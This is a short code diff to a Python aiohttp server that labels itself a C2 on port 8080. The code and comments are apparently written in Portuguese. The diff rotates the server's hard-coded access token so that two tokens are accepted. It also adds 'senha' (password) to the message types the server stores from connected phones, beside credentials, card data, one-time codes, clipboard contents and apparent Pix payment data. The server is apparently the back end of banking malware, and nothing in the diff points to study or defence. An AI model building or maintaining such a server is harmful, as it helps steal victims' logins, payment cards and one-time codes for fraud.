@@ -1,8 +1,9 @@
-﻿# server.py - C2, porta 8080
+# server.py - C2, porta 8080
 import asyncio, json, os, socket, time
 from aiohttp import web, WSMsgType
 
-TOKEN = os.environ.get("AVAL_TOKEN", "k7r2m9x4v1n8b5q3z6w0t9y2")
+TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+TOKENS = {"m4t7k2p9x6v3n8b5z1q0w7r2", "k7r2m9x4v1n8b5q3z6w0t9y2"}
 DEVS = {}
 VIEW = {}
 BUSY = set()
@@ -48,7 +49,7 @@ def devlist():
 
 
 def ok(req):
-    return req.query.get("t") == TOKEN
+    return req.query.get("t") in TOKENS
 
 
 async def bcast(o, only=None):
@@ -173,7 +174,7 @@ async def phone(req):
                                                    "win": o.get("win"), "o": o.get("o", ""),
                                                    "h": time.strftime("%H:%M:%S")}})
                     continue
-                elif o.get("t") in ("cred", "cartao", "otp", "clip", "pixvisto"):
+                elif o.get("t") in ("cred", "cartao", "otp", "clip", "pixvisto", "senha"):
                     cofre(o.get("t"), dev, o.get("o"))
                     await bcast({"k": "log", "d": o}, dev)
                 else:
